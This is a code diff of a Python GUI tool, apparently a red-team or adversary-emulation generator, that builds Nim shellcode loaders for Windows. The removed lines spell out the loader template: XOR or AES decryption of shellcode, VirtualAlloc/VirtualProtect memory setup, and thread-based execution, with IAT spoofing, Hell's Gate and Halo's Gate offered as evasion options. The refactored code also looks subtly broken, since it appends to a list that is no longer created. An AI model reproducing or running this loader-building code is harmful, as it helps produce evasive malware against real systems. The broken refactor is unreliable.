@@ -5,6 +5,8 @@ import modules.dll as dll
 import modules.halos_gate as halos_gate
 import modules.hells_gate as hells_gate
 import modules.iat as iat
+import modules.main as main
+
 import subprocess
 import os
 
@@ -32,134 +34,18 @@ class OteriaAdversaryApp:
         
         self.create_widgets()
 
-    def generate_main_function(self, evasion_options, encryption_options):
-        """Génère la fonction Main() adaptée aux options sélectionnées"""
+    
+
+     
         
-        main_lines = ["proc Main() ="]
-        
-        # Gestion du chiffrement
-        if encryption_options["xor"]:
-            main_lines.extend([
-                "  # Déchiffrement XOR",
-                "  let shellcode_decrypted = xor_tab(shellcode)",
-                ""
-            ])
-            shellcode_var = "shellcode_decrypted"
-        elif encryption_options["aes"]:
-            main_lines.extend([
-                "  # Configuration AES",
-                "  var iv = initial_vector()",
-                "  var key = generate_key()",
-                "  var tag: array[16, byte]",
-                "  var shellcode_enc: array[shellcode.len, byte]",
-                "  ",
-                "  # Chiffrement",
-                "  var ctx: GCM[aes256]",
-                "  ctx.init(key, iv, @[])",
-                "  ctx.encrypt(shellcode, shellcode_enc)",
-                "  ctx.getTag(tag)",
-                "  ctx.clear()",
-                ""
-            ])
-            shellcode_var = "shellcode_enc"
-        else:
-            shellcode_var = "shellcode"
-        
-        # Gestion de l'injection selon la technique
-        if evasion_options["iat"]:
-            main_lines.extend([
-                "  # IAT Spoofing",
-                "  let kernel32 = LoadLibraryA(\"kernel32.dll\")",
-                f"  let allocated = iat_VirtualAlloc(kernel32, {shellcode_var}.len)",
-                "",
-                f"  copyMem(allocated, unsafeAddr {shellcode_var}[0], {shellcode_var}.len)",
-                "",
-                "  var oldProtect: DWORD",
-                f"  let iat_protect = iat_VirtualProtect(kernel32, allocated, {shellcode_var}.len, PAGE_EXECUTE_READ, addr oldProtect)",
-                "",
-                "  if iat_protect == 0:",
-                "    echo \"VirtualProtect failed\"",
-                "    quit(1)",
-                "",
-                "  var threadId: DWORD",
-                "  let thread = iat_CreateThread(kernel32, addr threadId, cast[LPTHREAD_START_ROUTINE](allocated))",
-                "",
-                "  if thread == 0:",
-                "    echo \"Thread creation failed\"",
-                "    quit(1)",
-                "",
-                "  discard WaitForSingleObject(thread, INFINITE)",
-                "  discard CloseHandle(thread)"
-            ])
-        
-        elif evasion_options["hellsgate"] or evasion_options["halosgate"]:
-            gate_type = "hells" if evasion_options["hellsgate"] else "halos"
-            
-            main_lines.extend([
-                f"  # {gate_type.title()} Gate",
-                f"  let allocated = VirtualAlloc(nil, {shellcode_var}.len, MEM_COMMIT, PAGE_READWRITE)",
-                "",
-                f"  copyMem(allocated, unsafeAddr {shellcode_var}[0], {shellcode_var}.len)",
-                "",
-                "  var oldProtect: DWORD",
-                f"  discard VirtualProtect(allocated, cast[SIZE_T]({shellcode_var}.len), PAGE_EXECUTE_READ, addr oldProtect)",
-                "",
-                "  # Exécution avec syscall direct",
-                "  let shellcodeFunc = cast[proc() {.stdcall.}](allocated)",
-                "  shellcodeFunc()"
-            ])
-        
-        elif evasion_options["dll"]:
-            main_lines.extend([
-                "  # DLL Injection classique",
-                f"  let allocated = VirtualAlloc(nil, {shellcode_var}.len, MEM_COMMIT, PAGE_READWRITE)",
-                "",
-                f"  copyMem(allocated, unsafeAddr {shellcode_var}[0], {shellcode_var}.len)",
-                "",
-                "  var oldProtect: DWORD",
-                f"  discard VirtualProtect(allocated, cast[SIZE_T]({shellcode_var}.len), PAGE_EXECUTE_READ, addr oldProtect)",
-                "",
-                "  var threadId: DWORD",
-                "  let thread = CreateThread(",
-                "    nil,",
-                "    0,",
-                "    cast[LPTHREAD_START_ROUTINE](allocated),",
-                "    nil,",
-                "    0,",
-                "    addr threadId",
-                "  )",
-                "",
-                "  if thread == 0:",
-                "    echo \"Thread creation failed\"",
-                "    quit(1)",
-                "",
-                "  discard WaitForSingleObject(thread, INFINITE)",
-                "  discard CloseHandle(thread)"
-            ])
-        
-        return "\n".join(main_lines)
 
     def generate_nim_code(self, evasion_options, encryption_options, shellcode_declaration):
         """Génère le code Nim complet basé sur les options sélectionnées"""
-        
-        # En-tête du fichier
-        code_parts = [
-            "import winim/lean",
-            "import winim/core",
-            ""
-        ]
-        
-        # Ajouter imports AES si nécessaire
-        if encryption_options["aes"]:
-            code_parts.extend([
-                "import nimcrypto/[aes, gcm]",
-                ""
-            ])
+        code_parts.append(main.add_import)
+
         
         # Ajouter le shellcode directement depuis le fichier
         code_parts.append(shellcode_declaration)
-        code_parts.append("")
-        
         # Ajouter les fonctions selon les options
         
         # === Techniques d'évasion ===
@@ -180,15 +66,12 @@ class OteriaAdversaryApp:
             code_parts.append(cypher.aes_cypher())
         
         # === Fonction Main ===
-        main_code = self.generate_main_function(evasion_options, encryption_options)
+        main_code = main.generate_main_function(evasion_options, encryption_options)
+
+        #main_code = self.generate_main_function(evasion_options, encryption_options)
         code_parts.append(main_code)
         
-        # Appel de Main
-        code_parts.extend([
-            "",
-            "when isMainModule:",
-            "  Main()"
-        ])
+
         
         return "\n".join(code_parts)
 
@@ -344,8 +227,7 @@ class OteriaAdversaryApp:
         filename = filedialog.askopenfilename(
             title="Choisir un fichier d'entrée",
             filetypes=[
-                ("Fichiers exécutables", "*.exe"),
-                ("Fichiers DLL", "*.dll"),
+                ("Fichiers exécutables", "*.txt"),
                 ("Tous les fichiers", "*.*")
             ]
         )
